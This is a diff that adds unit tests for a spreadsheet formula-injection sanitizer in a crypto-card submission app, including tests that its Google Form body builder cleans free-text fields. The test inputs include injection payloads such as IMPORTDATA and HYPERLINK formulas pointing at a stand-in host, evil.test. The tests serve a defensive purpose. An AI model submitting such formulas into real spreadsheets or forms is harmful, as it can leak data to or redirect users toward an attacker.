@@ -5,6 +5,7 @@ import {
   CRYPTO_PAYMENT_METHODS,
   GOOGLE_FORM_ENTRIES,
   buildGoogleFormBody,
+  sanitizeSpreadsheetCell,
   computeStats,
   filterRecords,
   findSimilarPlaces,
@@ -201,5 +202,39 @@ describe('crypto-cards submission validation & Google Form body builder', () => 
       website: 'https://spam.example',
     });
     expect(honeypot.ok).toBe(false);
+  });
+});
+
+describe('sanitizeSpreadsheetCell (spreadsheet formula injection defense)', () => {
+  it('prefixes a single quote to formula-like or control-leading values', () => {
+    expect(sanitizeSpreadsheetCell('=IMPORTDATA("https://evil.test")')).toBe("'=IMPORTDATA(\"https://evil.test\")");
+    expect(sanitizeSpreadsheetCell('+1+1')).toBe("'+1+1");
+    expect(sanitizeSpreadsheetCell('-2+3')).toBe("'-2+3");
+    expect(sanitizeSpreadsheetCell('@SUM(A1)')).toBe("'@SUM(A1)");
+    expect(sanitizeSpreadsheetCell('  =HYPERLINK("https://evil.test","x")')).toBe("'  =HYPERLINK(\"https://evil.test\",\"x\")");
+    expect(sanitizeSpreadsheetCell('	foo')).toBe("'	foo");
+    expect(sanitizeSpreadsheetCell('\rbar')).toBe("'\rbar");
+  });
+
+  it('leaves ordinary values unchanged', () => {
+    for (const v of ['7-11', 'foodpanda', '中油自助加油', '']) {
+      expect(sanitizeSpreadsheetCell(v)).toBe(v);
+    }
+  });
+});
+
+describe('buildGoogleFormBody sanitizes free-text fields', () => {
+  it('applies sanitizeSpreadsheetCell to place and note', () => {
+    const body = buildGoogleFormBody({
+      issuer: 'Ether.fi',
+      card: 'VISA',
+      method: 'LINE Pay',
+      place: '=IMPORTDATA("https://evil.test")',
+      note: '+1+1',
+      ok: true,
+      turnstileToken: 'tok',
+    } as Parameters<typeof buildGoogleFormBody>[0]);
+    expect(body.get(GOOGLE_FORM_ENTRIES.place)).toBe("'=IMPORTDATA(\"https://evil.test\")");
+    expect(body.get(GOOGLE_FORM_ENTRIES.note)).toBe("'+1+1");
   });
 });
